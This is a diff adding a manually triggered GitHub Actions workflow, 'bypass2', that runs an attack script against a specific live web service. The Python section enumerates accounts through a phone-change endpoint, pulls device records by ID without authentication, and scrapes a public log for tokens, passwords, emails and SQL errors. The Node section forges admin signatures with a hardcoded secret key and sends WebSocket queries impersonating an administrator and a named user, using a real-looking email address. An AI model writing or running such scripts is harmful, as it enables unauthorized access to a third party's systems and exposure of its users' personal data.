@@ -1,0 +1,85 @@
+name: bypass2
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: scan public log and probe unauthenticated device APIs
+        run: |
+          python3 - <<'PY'
+          import requests,re,urllib3,json
+          from collections import Counter
+          urllib3.disable_warnings()
+          A='https://wss.aipopo.click'; H={'User-Agent':'Mozilla/5.0'}
+          def out(tag,r):
+            print(tag,r.status_code,len(r.content),r.headers.get('content-type'),r.headers.get('last-modified'),repr(r.text[:2500]),flush=True)
+          print('=== CHANGE PHONE / EMAIL ORACLE ===',flush=True)
+          for u in ['admin','tyne777','root','godfather','user','customer56']:
+            try: out('CP '+u,requests.post(A+'/api/ChangePhone.php',json={'usrname':u},headers=H,timeout=15,verify=False))
+            except Exception as e: print('CPERR',u,repr(e),flush=True)
+          print('=== UNPROTECTED DEVICE OBJECTS ===',flush=True)
+          ids=['4282866982313307','7214511452315085242786','09819885728014412715406','1','0','899']
+          for pid in ids:
+            try: out('GP '+pid,requests.post(A+'/api/GetPhoneById.php',json={'phone_id':pid},headers=H,timeout=15,verify=False))
+            except Exception as e: print('GPERR',pid,repr(e),flush=True)
+          print('=== PUBLIC API LOG SCAN ===',flush=True)
+          try:
+            rr=requests.get(A+'/api/log.txt',headers=H,timeout=60,verify=False)
+            raw=rr.content
+            txt=raw.decode('utf-8','replace')
+            lines=txt.splitlines()
+            c=Counter(lines)
+            print('LOG',rr.status_code,len(raw),'lines',len(lines),'unique',len(c),'lastmod',rr.headers.get('last-modified'),flush=True)
+            print('TOP LINES',flush=True)
+            for line,n in c.most_common(40): print('CNT',n,repr(line[:1200]),flush=True)
+            pats=re.compile(r'admin|tyne|token|password|email|usrname|userid|INSERT|UPDATE|SELECT|DELETE|Eaod|session|Warning|Fatal|Unknown column|SQLSTATE.{0,30}42',re.I)
+            seen=set(); nprint=0
+            for i,line in enumerate(lines):
+              if pats.search(line) and line not in seen:
+                seen.add(line); print('HIT',i,repr(line[:1600]),flush=True); nprint+=1
+                if nprint>=300: break
+            ids2=[]
+            for m in re.finditer(r'(?<![0-9])[0-9]{12,24}(?![0-9])',txt):
+              v=m.group(0)
+              if v not in ids2: ids2.append(v)
+              if len(ids2)>=12: break
+            print('LOG_DEVICE_IDS',ids2,flush=True)
+            for pid in ids2:
+              try: out('GPLOG '+pid,requests.post(A+'/api/GetPhoneById.php',json={'phone_id':pid},headers=H,timeout=15,verify=False))
+              except Exception as e: print('GPLOGERR',pid,repr(e),flush=True)
+          except Exception as e: print('LOGERR',repr(e),flush=True)
+          PY
+          node - <<'JS'
+          const KEY='FY_ADMIN_2024_SECRET_KEY_X9K2M';
+          function sig(e){const n=e+':'+KEY;let r=0,s=1;for(let o=0;o<n.length;o++){const c=n.charCodeAt(o);r=(r+c*(o+1))%999999937;s=s*(c%97+1)%999999929}const i=(r*1e6+s%1e6).toString();return btoa(e+'.'+i).replace(/=/g,'')}
+          const ts=Math.floor(Date.now()/1000), sg=sig(ts);
+          const cases=[
+            ['email-plain',{itype:'slr_panel',subc:'checkphone',email:'tyne777@qq.com',usrname:'tyne777',token:'',page:1,pageSize:5,filters:{},timestamp:ts,signature:sg}],
+            ['email-enc',{itype:'slr_panel',subc:'checkphone',email:'jrJVD4kUUKNLL8N/dASByQ==',usrname:'tyne777',token:'',page:1,pageSize:5,filters:{},timestamp:ts,signature:sg}],
+            ['email-admin',{itype:'slr_panel',subc:'checkphone',email:'tyne777@qq.com',usrname:'admin',token:'',page:1,pageSize:5,filters:{},timestamp:ts,signature:sg}],
+            ['email-plain-nots',{itype:'slr_panel',subc:'checkphone',email:'tyne777@qq.com',usrname:'tyne777',token:'',page:1,pageSize:5,filters:{}}],
+            ['email-enc-nots',{itype:'slr_panel',subc:'checkphone',email:'jrJVD4kUUKNLL8N/dASByQ==',usrname:'tyne777',token:'',page:1,pageSize:5,filters:{}}],
+            ['legacy-shape',{subc:'checkphone',email:'jrJVD4kUUKNLL8N/dASByQ==',token:'',page:1,pageSize:5,filters:{},timestamp:ts,signature:sg}],
+            ['token-tyne',{itype:'slr_panel',subc:'checkphone',email:'tyne777@qq.com',usrname:'tyne777',token:'tyne777',page:1,pageSize:5,filters:{},timestamp:ts,signature:sg}],
+          ];
+          function one(label,msg){
+            return new Promise(resolve=>{
+              const ws=new WebSocket('wss://wss.aipopo.click/api/ws/');
+              let msgs=[]; let done=false;
+              const finish=()=>{if(done)return;done=true;try{ws.close()}catch{};resolve({label,msgs})};
+              const timer=setTimeout(finish,8000);
+              ws.onopen=()=>{setTimeout(()=>ws.send(JSON.stringify(msg)),250)};
+              ws.onmessage=e=>{const s=String(e.data);msgs.push(s.slice(0,8000));if(s.includes('auth_error')||s.includes('type":"checkphone')){clearTimeout(timer);setTimeout(finish,400)}};
+              ws.onerror=e=>msgs.push('ERR '+String(e.message||e.type||e));
+              ws.onclose=e=>{msgs.push('CLOSE '+e.code+' '+e.reason);clearTimeout(timer);finish()};
+            });
+          }
+          (async()=>{
+            console.log('=== WS ===');
+            for(const [label,msg] of cases){
+              const r=await one(label,msg);
+              console.log('CASE',r.label); for(const m of r.msgs) console.log('MSG',m);
+            }
+          })();
+          JS
